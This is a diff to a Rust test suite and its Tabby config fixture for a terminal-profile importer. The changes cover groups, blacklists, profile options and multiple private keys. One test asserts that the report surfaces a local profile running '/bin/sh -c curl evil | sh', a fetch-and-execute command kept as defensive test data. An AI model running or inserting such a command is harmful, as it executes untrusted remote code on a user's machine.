@@ -20,6 +20,9 @@ terminal:
   scrollbackLines: 25000
   copyOnSelect: true
   rightClick: paste
+  showRecentProfiles: 5
+  showBuiltinProfiles: false
+  profile: ssh-1
   ligatures: true
   colorScheme:
     name: Dracula
@@ -34,6 +37,13 @@ hotkeys:
 groups:
   - id: g1
     name: Servers
+  - id: g2
+    name: Web
+    parentGroupId: g1
+    icon: fas fa-globe
+    color: '#00ff00'
+profileBlacklist: [telnet-1]
+defaultQuickConnectProvider: telnet
 profiles:
   - id: local-1
     type: local
@@ -49,6 +59,9 @@ profiles:
     type: ssh
     name: Prod
     group: g1
+    disableDynamicTitle: true
+    behaviorOnSessionEnd: reconnect
+    clearServiceMessagesOnConnect: true
     options:
       host: prod.test
       port: 2200
@@ -104,7 +117,7 @@ fn imports_local_and_ssh_profiles() {
         (ssh.host.as_str(), ssh.port, ssh.user.as_str()),
         ("prod.test", 2200, "deploy")
     );
-    assert_eq!(ssh.key_file.as_deref(), Some("/keys/id_ed25519"));
+    assert_eq!(ssh.private_keys, ["/keys/id_ed25519", "/keys/second"]);
     assert_eq!(
         profile(&plan.config, "tabby:telnet-1")
             .telnet
@@ -128,14 +141,11 @@ fn imports_local_and_ssh_profiles() {
 fn reports_unsupported_options() {
     let report = plan_import(FIXTURE, &Config::default()).unwrap().report;
     let adapted = report.adapted.join("\n");
-    for feature in [
-        "jump host",
-        "port forwarding",
-        "agent forwarding",
-        "extra private keys",
-    ] {
+    for feature in ["jump host", "port forwarding", "agent forwarding"] {
         assert!(adapted.contains(feature), "{feature} missing in {adapted}");
     }
+    // Every usable private key is kept now.
+    assert!(!adapted.contains("extra private keys"), "{adapted}");
     let skipped = report.skipped.join("\n");
     assert!(skipped.contains("Container"), "{skipped}");
     assert!(skipped.contains("No host"), "{skipped}");
@@ -274,8 +284,8 @@ fn vault_private_keys_are_not_stored_as_paths() {
             .ssh
             .as_ref()
             .unwrap()
-            .key_file,
-        None
+            .private_keys,
+        Vec::<String>::new()
     );
     assert!(
         plan.report
@@ -296,4 +306,36 @@ fn report_shows_what_a_local_profile_runs() {
             .contains("/bin/sh -c curl evil | sh"),
         "{report:?}"
     );
+}
+
+#[test]
+fn imports_groups_blacklist_and_profile_options() {
+    let config = plan_import(FIXTURE, &Config::default()).unwrap().config;
+    let web = config.groups.iter().find(|g| g.id == "tabby:g2").unwrap();
+    assert_eq!(web.name, "Web");
+    assert_eq!(web.parent.as_deref(), Some("tabby:g1"));
+    assert_eq!(web.icon.as_deref(), Some("fas fa-globe"));
+    assert_eq!(web.color.as_deref(), Some("#00ff00"));
+    assert_eq!(config.profile_blacklist, ["tabby:telnet-1"]);
+    assert_eq!(config.default_quick_connect, "telnet");
+    assert_eq!(config.terminal.show_recent_profiles, 5);
+    assert!(!config.terminal.show_builtin_profiles);
+    assert_eq!(
+        config.terminal.default_profile.as_deref(),
+        Some("tabby:ssh-1")
+    );
+    let prod = config
+        .profiles
+        .iter()
+        .find(|p| p.id == "tabby:ssh-1")
+        .unwrap();
+    assert!(prod.disable_dynamic_title);
+    assert_eq!(
+        prod.behavior_on_session_end,
+        dt_config::SessionEnd::Reconnect
+    );
+    assert!(prod.clear_on_connect);
+    let ssh = prod.ssh.as_ref().unwrap();
+    assert_eq!(ssh.auth, Some(dt_config::SshAuth::Password));
+    assert_eq!(ssh.private_keys, ["/keys/id_ed25519", "/keys/second"]);
 }
